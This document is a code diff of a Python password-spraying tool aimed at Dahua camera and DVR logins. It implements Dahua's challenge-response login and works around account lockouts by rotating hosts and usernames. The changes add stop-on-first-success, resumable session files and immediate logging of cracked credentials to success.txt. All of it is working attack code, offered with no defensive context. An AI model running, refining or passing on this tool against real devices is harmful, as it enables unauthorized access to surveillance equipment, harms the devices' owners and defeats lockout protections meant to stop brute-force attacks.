@@ -11,6 +11,7 @@ TWO MODES depending on --user argument:
     where we left off (NOT from the beginning).
   • Cycle through ALL hosts; after the last host wrap back to host-1.
   • Keep rotating until every password has been tried on every host.
+  • STOP IMMEDIATELY on first success.
 
   Multi-username mode   (--user users.txt  with 2+ lines)
   ─────────────────────────────────────────────────────────────────────
@@ -18,16 +19,23 @@ TWO MODES depending on --user argument:
   • On lockout → switch to username-2, SAME host, continue passwords.
   • All usernames locked on this host → move to next host.
   • Do NOT carry over lockout state to the next host.
+  • STOP IMMEDIATELY on first success.
 
 CTRL+C:
-  Prints exact host / user / password line numbers currently being tested.
-  Resume with:  --continue <host_line> <user_line> <pass_line>
+  • Prints exact host / user / password line numbers currently running.
+  • Saves a session file (dahua_session.json by default) automatically.
+  • Resume with:  --continue dahua_session.json
+
+SUCCESS:
+  • Stops immediately, prints the credential.
+  • Appends to success.txt in real time (one line per hit).
+  • Session file is also updated so you know where to resume.
 
 Usage:
   python3 dahua_spray.py --host hosts.txt --user admin     --password passwords.txt
   python3 dahua_spray.py --host hosts.txt --user users.txt --password passwords.txt
   python3 dahua_spray.py --host hosts.txt --user admin     --password passwords.txt \\
-      --continue 3 1 7 --output found.json
+      --continue dahua_session.json
 """
 
 import argparse
@@ -50,27 +58,84 @@ USE_COLOUR = sys.stdout.isatty()
 def _c(code, text):
     return f"\033[{code}m{text}\033[0m" if USE_COLOUR else text
 
-def ok(msg):    print(_c("92", f"[+] {msg}"), flush=True)
-def err(msg):   print(_c("91", f"[-] {msg}"), flush=True)
-def warn(msg):  print(_c("93", f"[!] {msg}"), flush=True)
-def info(msg):  print(_c("96", f"[*] {msg}"), flush=True)
-def head(msg):  print(_c("95", msg), flush=True)
+def ok(msg):    print(_c("92",  f"[+] {msg}"), flush=True)
+def err(msg):   print(_c("91",  f"[-] {msg}"), flush=True)
+def warn(msg):  print(_c("93",  f"[!] {msg}"), flush=True)
+def info(msg):  print(_c("96",  f"[*] {msg}"), flush=True)
+def head(msg):  print(_c("95",  msg),           flush=True)
+def bold(msg):  print(_c("1",   msg),           flush=True)
 
 
-# ── Shared state updated every attempt — read by Ctrl+C handler ──────────────
+# ── Shared state (updated every attempt, read by signal handler) ──────────────
 _state: dict = {}
+SESSION_FILE = "dahua_session.json"   # overridden by --session flag
+SUCCESS_FILE = "success.txt"
 
 
+# ── Session helpers ───────────────────────────────────────────────────────────
+def save_session(path: str, state: dict) -> None:
+    """Write current position to session file (always replace)."""
+    payload = {
+        "saved_at":  datetime.now().isoformat(timespec="seconds"),
+        "host_line": state.get("host_line"),
+        "user_line": state.get("user_line"),
+        "pass_line": state.get("pass_line"),
+        "host":      state.get("host"),
+        "user":      state.get("user"),
+        "password":  state.get("password"),
+        "mode":      state.get("mode", "unknown"),
+    }
+    with open(path, "w", encoding="utf-8") as fh:
+        json.dump(payload, fh, indent=2)
+
+
+def load_session(path: str) -> tuple:
+    """Load a session file and return (host_line, user_line, pass_line) 1-based."""
+    if not os.path.isfile(path):
+        err(f"Session file not found: {path}")
+        sys.exit(1)
+    with open(path, "r", encoding="utf-8") as fh:
+        data = json.load(fh)
+    h = data.get("host_line")
+    u = data.get("user_line")
+    p = data.get("pass_line")
+    if None in (h, u, p):
+        err(f"Session file is missing fields (host_line/user_line/pass_line): {path}")
+        sys.exit(1)
+    info(f"Loaded session: host={h}, user={u}, pass={p}  "
+         f"(was testing {data.get('host')} / {data.get('user')} / {data.get('password')})")
+    return int(h), int(u), int(p)
+
+
+def append_success(host: str, username: str, password: str) -> None:
+    """Append a found credential to success.txt immediately."""
+    line = (f"[{datetime.now().isoformat(timespec='seconds')}]  "
+            f"{host}  {username}:{password}\n")
+    with open(SUCCESS_FILE, "a", encoding="utf-8") as fh:
+        fh.write(line)
+
+
+# ── Signal handler ────────────────────────────────────────────────────────────
 def _sigint_handler(sig, frame):
     print(flush=True)
     warn("Interrupted by Ctrl+C")
+
     if _state:
-        h_ln = _state.get("host_line",  "?")
-        u_ln = _state.get("user_line",  "?")
-        p_ln = _state.get("pass_line",  "?")
-        host = _state.get("host",       "?")
-        user = _state.get("user",       "?")
-        pw   = _state.get("password",   "?")
+        h_ln = _state.get("host_line", "?")
+        u_ln = _state.get("user_line", "?")
+        p_ln = _state.get("pass_line", "?")
+        host = _state.get("host",      "?")
+        user = _state.get("user",      "?")
+        pw   = _state.get("password",  "?")
+
+        # Save session file
+        try:
+            save_session(SESSION_FILE, _state)
+            session_saved = True
+        except Exception as e:
+            session_saved = False
+            warn(f"Could not save session file: {e}")
+
         print(flush=True)
         head("╔══════════════════════════════════════════════════════╗")
         head("║              CURRENT POSITION                        ║")
@@ -79,19 +144,34 @@ def _sigint_handler(sig, frame):
         head(f"║  Username (line {str(u_ln).ljust(4)}) : {user}")
         head(f"║  Password (line {str(p_ln).ljust(4)}) : {pw}")
         head("╠══════════════════════════════════════════════════════╣")
-        head("║  To resume, add this flag to your command:           ║")
-        head(f"║    --continue {h_ln} {u_ln} {p_ln}")
+        if session_saved:
+            head(f"║  Session saved → {SESSION_FILE}")
+            head(f"║  Resume with:  --continue {SESSION_FILE}")
+        else:
+            head(f"║  Resume with:  --continue {h_ln} {u_ln} {p_ln}")
         head("╚══════════════════════════════════════════════════════╝")
+
     found = _state.get("successes", [])
     if found:
         print(flush=True)
         ok(f"Credentials found so far ({len(found)}):")
         for r in found:
             ok(f"  {r['host']}  {r['username']}:{r['password']}")
+        ok(f"Also saved in: {SUCCESS_FILE}")
+
     sys.exit(130)
 
 
 signal.signal(signal.SIGINT, _sigint_handler)
+
+
+# ── Exception used to bubble a success up through nested loops ────────────────
+class SuccessFound(Exception):
+    """Raised immediately when a valid credential is found."""
+    def __init__(self, host, username, password):
+        self.host     = host
+        self.username = username
+        self.password = password
 
 
 # ── File helpers ──────────────────────────────────────────────────────────────
@@ -141,13 +221,8 @@ class DahuaAuth:
             return json.loads(r.read().decode())
 
     def try_login(self, username: str, password: str) -> bool:
-        """
-        Returns True on success.
-        Raises LockoutError when the account is now locked.
-        Raises urllib / OS errors on network failure.
-        """
         # Step 1 — get challenge
-        r1     = self._post({
+        r1      = self._post({
             "method": "global.login",
             "params": {"userName": username, "password": "",
                        "clientType": "Web3.0"},
@@ -158,7 +233,7 @@ class DahuaAuth:
         if not (realm and random_):
             raise ValueError(f"Unexpected challenge: {r1}")
 
-        # Step 2 — hash and submit (Dahua documented scheme)
+        # Step 2 — hash and submit
         inner = hashlib.md5(
             f"{username}:{realm}:{password}".encode()
         ).hexdigest().upper()
@@ -181,14 +256,13 @@ class DahuaAuth:
         lock_s = p.get("remainLockSecond", 0)
         ecode  = r2.get("error", {}).get("code", 0)
 
-        # code 268632081 = locked; remain==0 = last attempt just used
         if lock_s > 0 or remain == 0 or ecode == 268632081:
             raise LockoutError(max(lock_s, 1))
 
-        return False   # wrong password, still attempts left
+        return False
 
 
-# ── Progress display ──────────────────────────────────────────────────────────
+# ── Shared attempt helper ─────────────────────────────────────────────────────
 def _show(h_ln, tot_h, host, u_ln, tot_u, user, p_ln, tot_p, pw):
     info(
         f"  H[{h_ln}/{tot_h}] {host:<18}"
@@ -197,29 +271,47 @@ def _show(h_ln, tot_h, host, u_ln, tot_u, user, p_ln, tot_p, pw):
     )
 
 
+def _handle_success(host, username, password, successes):
+    """
+    Called the moment a valid credential is confirmed.
+    Writes to success.txt, updates state, prints banner, raises SuccessFound.
+    """
+    record = {
+        "host": host, "username": username, "password": password,
+        "timestamp": datetime.now().isoformat(timespec="seconds"),
+    }
+    successes.append(record)
+    _state["successes"] = successes
+
+    # Append to success.txt immediately
+    append_success(host, username, password)
+
+    # Big success banner
+    print(flush=True)
+    bold("╔══════════════════════════════════════════════════════╗")
+    bold("║                  ✓  FOUND  ✓                         ║")
+    bold("╠══════════════════════════════════════════════════════╣")
+    bold(f"║  Host     : {host}")
+    bold(f"║  Username : {username}")
+    bold(f"║  Password : {password}")
+    bold(f"║  Saved to : {SUCCESS_FILE}")
+    bold("╚══════════════════════════════════════════════════════╝")
+    print(flush=True)
+
+    raise SuccessFound(host, username, password)
+
+
 # ══════════════════════════════════════════════════════════════════════════════
 #  MODE 1 — SINGLE USERNAME  (rotate hosts on lockout, wrap around)
 # ══════════════════════════════════════════════════════════════════════════════
 def run_single_user(hosts, username, passwords, delay, http_timeout,
                     start_host_idx, start_pass_idx):
-    """
-    Algorithm
-    ---------
-    Maintain a global pass pointer `p_cursor` (which password we're on).
-    For each host (cycling):
-      - attempt passwords starting at p_cursor.
-      - on lockout: record p_cursor, advance to next host, keep p_cursor.
-      - on normal exhaustion (no lockout): p_cursor stays at 0 for next host
-        because we've already tried everything.
-    Track, per host, which password indices were actually tested.
-    Stop when every password has been attempted on every host at least once.
-    """
-    successes  = []
-    total_h    = len(hosts)
-    total_p    = len(passwords)
+    successes = []
+    total_h   = len(hosts)
+    total_p   = len(passwords)
+    tried_on  = defaultdict(set)   # host_idx → set of pass indices tried
 
-    # tried_on[host_idx] = set of password indices attempted on that host
-    tried_on   = defaultdict(set)
+    _state["mode"] = "single"
 
     head(f"\n{'─'*60}")
     head(f"  MODE: SINGLE-USER  |  user='{username}'")
@@ -227,100 +319,96 @@ def run_single_user(hosts, username, passwords, delay, http_timeout,
     head(f"  Starting → host line {start_host_idx+1}, pass line {start_pass_idx+1}")
     head(f"{'─'*60}\n")
 
-    h_idx    = start_host_idx   # current host (0-based)
-    p_cursor = start_pass_idx   # password index to start from on next host entry
-    visited  = 0                # how many hosts entered in this rotation
-    rotations= 0
+    h_idx    = start_host_idx
+    p_cursor = start_pass_idx
+    rotations = 0
 
-    while True:
-        # Stopping condition: all passwords tried on all hosts
-        if all(len(tried_on[i]) >= total_p for i in range(total_h)):
-            info("All passwords tried on all hosts — done.")
-            break
-
-        host   = hosts[h_idx]
-        h_line = h_idx + 1
-
-        info(f"── Host [{h_line}/{total_h}] {host} ─────────────────────")
-
-        if not tcp_open(host, port=80, timeout=2.0):
-            warn(f"  {host}: unreachable, skipping.")
-            h_idx    = (h_idx + 1) % total_h
-            visited += 1
-            if visited >= total_h * (rotations + 2):
-                warn("All hosts unreachable — stopping.")
-                break
-            continue
-
-        auth   = DahuaAuth(host, timeout=http_timeout)
-        locked = False
-
-        # Start from p_cursor, wrap once if we haven't covered everything
-        p_idx  = p_cursor
-
+    try:
         while True:
-            if p_idx >= total_p:
-                # Reached end — check if there are untried passwords at the start
-                untried = [i for i in range(p_cursor)
-                           if i not in tried_on[h_idx]]
-                if untried:
-                    p_idx = untried[0]
-                else:
-                    break   # fully covered this host
+            # Done when all passwords tried on all hosts
+            if all(len(tried_on[i]) >= total_p for i in range(total_h)):
+                info("All passwords tried on all hosts — done.")
+                break
 
-            password = passwords[p_idx]
-            p_line   = p_idx + 1
+            host   = hosts[h_idx]
+            h_line = h_idx + 1
 
-            if p_idx in tried_on[h_idx]:
-                p_idx += 1
+            info(f"── Host [{h_line}/{total_h}] {host} ─────────────────────")
+
+            if not tcp_open(host, port=80, timeout=2.0):
+                warn(f"  {host}: unreachable, skipping.")
+                h_idx = (h_idx + 1) % total_h
+                rotations += 1
+                if rotations > total_h * (total_p + 1):
+                    warn("Safety limit reached — stopping.")
+                    break
                 continue
 
-            # ── update Ctrl+C state ──
-            _state.update({
-                "host": host,      "host_line": h_line,
-                "user": username,  "user_line": 1,
-                "password": password, "pass_line": p_line,
-                "successes": successes,
-            })
+            auth   = DahuaAuth(host, timeout=http_timeout)
+            locked = False
+            p_idx  = p_cursor
 
-            _show(h_line, total_h, host, 1, 1, username,
-                  p_line, total_p, password)
+            while True:
+                if p_idx >= total_p:
+                    untried = [i for i in range(p_cursor)
+                               if i not in tried_on[h_idx]]
+                    if untried:
+                        p_idx = untried[0]
+                    else:
+                        break
 
-            try:
-                if auth.try_login(username, password):
-                    ok(f"  ✓ SUCCESS  {host}  {username}:{password}")
-                    successes.append({
-                        "host": host, "username": username,
-                        "password": password,
-                        "timestamp": datetime.now().isoformat(timespec="seconds"),
-                    })
-                    _state["successes"] = successes
-                else:
-                    err(f"  ✗ fail")
-                tried_on[h_idx].add(p_idx)
-                p_idx += 1
-                time.sleep(delay)
+                password = passwords[p_idx]
+                p_line   = p_idx + 1
 
-            except LockoutError as lk:
-                warn(f"  LOCKED ({lk.remain_seconds}s) — next host, "
-                     f"continuing from pass line {p_line}")
-                tried_on[h_idx].add(p_idx)
-                p_cursor = p_idx   # next host picks up from here
-                locked   = True
-                break
+                if p_idx in tried_on[h_idx]:
+                    p_idx += 1
+                    continue
 
-            except (urllib.error.URLError, OSError, ValueError) as e:
-                warn(f"  ERROR: {e}")
-                tried_on[h_idx].add(p_idx)
-                p_idx += 1
-                time.sleep(delay)
+                _state.update({
+                    "host": host,      "host_line": h_line,
+                    "user": username,  "user_line": 1,
+                    "password": password, "pass_line": p_line,
+                    "successes": successes,
+                })
 
-        if not locked:
-            p_cursor = 0   # exhausted this host without lockout; next starts fresh
+                _show(h_line, total_h, host,
+                      1, 1, username,
+                      p_line, total_p, password)
 
-        h_idx    = (h_idx + 1) % total_h
-        rotations += 1
-        visited  += 1
+                try:
+                    if auth.try_login(username, password):
+                        # ── SUCCESS: stop immediately ──
+                        _handle_success(host, username, password, successes)
+
+                    else:
+                        err(f"  ✗ fail")
+
+                    tried_on[h_idx].add(p_idx)
+                    p_idx += 1
+                    time.sleep(delay)
+
+                except LockoutError as lk:
+                    warn(f"  LOCKED ({lk.remain_seconds}s) — next host, "
+                         f"continuing from pass line {p_line}")
+                    tried_on[h_idx].add(p_idx)
+                    p_cursor = p_idx
+                    locked   = True
+                    break
+
+                except (urllib.error.URLError, OSError, ValueError) as e:
+                    warn(f"  ERROR: {e}")
+                    tried_on[h_idx].add(p_idx)
+                    p_idx += 1
+                    time.sleep(delay)
+
+            if not locked:
+                p_cursor = 0
+
+            h_idx = (h_idx + 1) % total_h
+            rotations += 1
+
+    except SuccessFound:
+        pass   # clean exit after success banner
 
     return successes
 
@@ -330,19 +418,12 @@ def run_single_user(hosts, username, passwords, delay, http_timeout,
 # ══════════════════════════════════════════════════════════════════════════════
 def run_multi_user(hosts, usernames, passwords, delay, http_timeout,
                    start_host_idx, start_user_idx, start_pass_idx):
-    """
-    For each host:
-      username-0: try passwords sequentially.
-        lockout → mark user-0 locked, switch to username-1, continue passwords.
-        username-1: try passwords from where user-0 locked.
-          lockout → mark user-1 locked, switch to username-2, ...
-        All usernames locked on this host → move to next host.
-      DO NOT carry lockout state to the next host.
-    """
     successes = []
     total_h   = len(hosts)
     total_u   = len(usernames)
     total_p   = len(passwords)
+
+    _state["mode"] = "multi"
 
     head(f"\n{'─'*60}")
     head(f"  MODE: MULTI-USER  |  users={total_u}")
@@ -351,91 +432,84 @@ def run_multi_user(hosts, usernames, passwords, delay, http_timeout,
          f"user line {start_user_idx+1}, pass line {start_pass_idx+1}")
     head(f"{'─'*60}\n")
 
-    for h_idx in range(start_host_idx, total_h):
-        host   = hosts[h_idx]
-        h_line = h_idx + 1
+    try:
+        for h_idx in range(start_host_idx, total_h):
+            host   = hosts[h_idx]
+            h_line = h_idx + 1
 
-        head(f"── Host [{h_line}/{total_h}] {host} ─────────────────────")
+            head(f"── Host [{h_line}/{total_h}] {host} ─────────────────────")
 
-        if not tcp_open(host, port=80, timeout=2.0):
-            warn(f"  {host}: unreachable, skipping.")
-            continue
-
-        auth         = DahuaAuth(host, timeout=http_timeout)
-        locked_users = set()   # user indices locked ON THIS HOST only
-
-        # Resume offset — only applies to the first host after --continue
-        u_start = start_user_idx if h_idx == start_host_idx else 0
-        p_start = start_pass_idx if h_idx == start_host_idx else 0
-
-        for u_idx in range(u_start, total_u):
-            username = usernames[u_idx]
-            u_line   = u_idx + 1
-
-            if u_idx in locked_users:
-                info(f"  Skip locked user: {username}")
+            if not tcp_open(host, port=80, timeout=2.0):
+                warn(f"  {host}: unreachable, skipping.")
                 continue
 
-            # Each new username on the same host starts from the
-            # password that caused the previous lockout (p_cursor tracks this).
-            # On first user (or after a non-lockout exhaustion) start from 0.
-            p_cursor = p_start if u_idx == u_start else 0
+            auth         = DahuaAuth(host, timeout=http_timeout)
+            locked_users = set()
 
-            for p_idx in range(p_cursor, total_p):
-                password = passwords[p_idx]
-                p_line   = p_idx + 1
+            u_start = start_user_idx if h_idx == start_host_idx else 0
+            p_start = start_pass_idx if h_idx == start_host_idx else 0
 
-                # ── update Ctrl+C state ──
-                _state.update({
-                    "host": host,         "host_line": h_line,
-                    "user": username,     "user_line": u_line,
-                    "password": password, "pass_line": p_line,
-                    "successes": successes,
-                })
+            for u_idx in range(u_start, total_u):
+                username = usernames[u_idx]
+                u_line   = u_idx + 1
 
-                _show(h_line, total_h, host, u_line, total_u, username,
-                      p_line, total_p, password)
+                if u_idx in locked_users:
+                    info(f"  Skip locked user: {username}")
+                    continue
 
-                try:
-                    if auth.try_login(username, password):
-                        ok(f"  ✓ SUCCESS  {host}  {username}:{password}")
-                        successes.append({
-                            "host": host, "username": username,
-                            "password": password,
-                            "timestamp": datetime.now().isoformat(
-                                timespec="seconds"),
-                        })
-                        _state["successes"] = successes
-                    else:
-                        err(f"  ✗ fail")
-                    time.sleep(delay)
+                p_cursor = p_start if u_idx == u_start else 0
 
-                except LockoutError as lk:
-                    warn(
-                        f"  LOCKED ({lk.remain_seconds}s)  "
-                        f"user='{username}' — switching username"
-                    )
-                    locked_users.add(u_idx)
-                    # Next username will continue from THIS password index
-                    p_start = p_idx
-                    break   # break password loop → next username
+                for p_idx in range(p_cursor, total_p):
+                    password = passwords[p_idx]
+                    p_line   = p_idx + 1
 
-                except (urllib.error.URLError, OSError, ValueError) as e:
-                    warn(f"  ERROR: {e}")
-                    time.sleep(delay)
+                    _state.update({
+                        "host": host,         "host_line": h_line,
+                        "user": username,     "user_line": u_line,
+                        "password": password, "pass_line": p_line,
+                        "successes": successes,
+                    })
 
-        # After exhausting all users on this host
-        all_locked = len(locked_users) >= total_u - u_start
-        if all_locked:
-            warn(f"  All users locked on {host} — moving to next host.\n")
-        else:
-            info(f"  Finished {host}.\n")
+                    _show(h_line, total_h, host,
+                          u_line, total_u, username,
+                          p_line, total_p, password)
+
+                    try:
+                        if auth.try_login(username, password):
+                            # ── SUCCESS: stop immediately ──
+                            _handle_success(host, username, password, successes)
+
+                        else:
+                            err(f"  ✗ fail")
+                        time.sleep(delay)
+
+                    except LockoutError as lk:
+                        warn(f"  LOCKED ({lk.remain_seconds}s)  "
+                             f"user='{username}' — switching username")
+                        locked_users.add(u_idx)
+                        p_start = p_idx
+                        break
+
+                    except (urllib.error.URLError, OSError, ValueError) as e:
+                        warn(f"  ERROR: {e}")
+                        time.sleep(delay)
+
+            all_locked = len(locked_users) >= total_u - u_start
+            if all_locked:
+                warn(f"  All users locked on {host} — moving to next host.\n")
+            else:
+                info(f"  Finished {host}.\n")
+
+    except SuccessFound:
+        pass   # clean exit after success banner
 
     return successes
 
 
 # ── Entry point ───────────────────────────────────────────────────────────────
 def main():
+    global SESSION_FILE
+
     parser = argparse.ArgumentParser(
         description="Dahua credential tester — lockout-aware, Ctrl+C resumable",
         formatter_class=argparse.RawDescriptionHelpFormatter,
@@ -452,11 +526,17 @@ def main():
     parser.add_argument("--timeout",  type=float, default=5.0, metavar="SEC",
                         help="HTTP timeout in seconds (default: 5.0)")
     parser.add_argument("--output",   metavar="FILE", default=None,
-                        help="Write found credentials to this JSON file")
-    parser.add_argument("--continue", dest="resume", nargs=3,
-                        metavar=("HOST_LINE", "USER_LINE", "PASS_LINE"),
-                        help="Resume from 1-based line numbers (printed on Ctrl+C)")
+                        help="Write found credentials to this JSON file at the end")
+    parser.add_argument("--session",  metavar="FILE", default="dahua_session.json",
+                        help="Session file path for Ctrl+C save/resume "
+                             "(default: dahua_session.json)")
+    parser.add_argument("--continue", dest="resume", metavar="FILE_OR_3NUMS",
+                        nargs="+",
+                        help="Resume: pass a session file  OR  3 numbers "
+                             "HOST_LINE USER_LINE PASS_LINE")
     args = parser.parse_args()
+
+    SESSION_FILE = args.session   # let signal handler know the path
 
     # ── Load lists ────────────────────────────────────────────────────────────
     hosts     = load_lines(args.host)
@@ -467,7 +547,6 @@ def main():
     if not passwords:
         err("No passwords in password file."); sys.exit(1)
 
-    # Resolve --user: file with multiple lines  OR  single inline username
     if os.path.isfile(args.user):
         usernames   = load_lines(args.user)
         single_mode = len(usernames) == 1
@@ -478,27 +557,38 @@ def main():
         usernames   = [username]
 
     # ── Parse --continue ──────────────────────────────────────────────────────
+    start_h = start_u = start_p = 0
+
     if args.resume:
-        try:
-            sh, su, sp = [int(x) for x in args.resume]
-        except ValueError:
-            err("--continue needs three integers: HOST_LINE USER_LINE PASS_LINE")
+        rv = args.resume
+        if len(rv) == 1:
+            # Session file path
+            sh, su, sp = load_session(rv[0])
+            start_h = max(0, sh - 1)
+            start_u = max(0, su - 1)
+            start_p = max(0, sp - 1)
+        elif len(rv) == 3:
+            try:
+                sh, su, sp = int(rv[0]), int(rv[1]), int(rv[2])
+            except ValueError:
+                err("--continue with 3 values needs integers: HOST_LINE USER_LINE PASS_LINE")
+                sys.exit(1)
+            start_h = max(0, sh - 1)
+            start_u = max(0, su - 1)
+            start_p = max(0, sp - 1)
+        else:
+            err("--continue takes either 1 argument (session file) or 3 (line numbers)")
             sys.exit(1)
-        start_h = max(0, sh - 1)
-        start_u = max(0, su - 1)
-        start_p = max(0, sp - 1)
+
         if start_h >= len(hosts):
-            err(f"Host line {sh} out of range (file has {len(hosts)} entries).")
+            err(f"Host line out of range (file has {len(hosts)} entries).")
             sys.exit(1)
         if start_u >= len(usernames):
-            err(f"User line {su} out of range (file has {len(usernames)} entries).")
+            err(f"User line out of range (file has {len(usernames)} entries).")
             sys.exit(1)
         if start_p >= len(passwords):
-            err(f"Pass line {sp} out of range (file has {len(passwords)} entries).")
+            err(f"Pass line out of range (file has {len(passwords)} entries).")
             sys.exit(1)
-        info(f"Resuming from host={sh}, user={su}, pass={sp}")
-    else:
-        start_h = start_u = start_p = 0
 
     # ── Banner ────────────────────────────────────────────────────────────────
     mode_label = "SINGLE-USER" if single_mode else "MULTI-USER"
@@ -510,7 +600,10 @@ def main():
          f"({'direct: ' + username if single_mode else args.user})")
     info(f"  Passwords  : {len(passwords)}")
     info(f"  Delay      : {args.delay}s   Timeout: {args.timeout}s")
-    info(f"  Ctrl+C     : shows position + --continue command")
+    info(f"  Session    : {SESSION_FILE}  (auto-saved on Ctrl+C)")
+    info(f"  Successes  : {SUCCESS_FILE}  (appended immediately on hit)")
+    info(f"  Stops      : immediately on first success")
+    info(f"  Ctrl+C     : saves session + shows resume command")
     head("╚══════════════════════════════════════════════════════╝\n")
 
     t0 = time.time()
@@ -533,7 +626,7 @@ def main():
 
     elapsed = time.time() - t0
 
-    # ── Summary ───────────────────────────────────────────────────────────────
+    # ── Final summary ─────────────────────────────────────────────────────────
     print()
     head("╔══════════════════════════════════════════════════════╗")
     head("║   FINAL RESULTS")
@@ -542,10 +635,11 @@ def main():
         ok(f"Found {len(results)} credential(s) in {elapsed:.1f}s:")
         for r in results:
             ok(f"  {r['host']:20}  {r['username']}:{r['password']}")
+        ok(f"Saved in: {SUCCESS_FILE}")
         if args.output:
             with open(args.output, "w", encoding="utf-8") as fh:
                 json.dump(results, fh, indent=2)
-            ok(f"Saved → {args.output}")
+            ok(f"JSON also saved → {args.output}")
     else:
         warn(f"No credentials found after {elapsed:.1f}s.")
     head("╚══════════════════════════════════════════════════════╝")
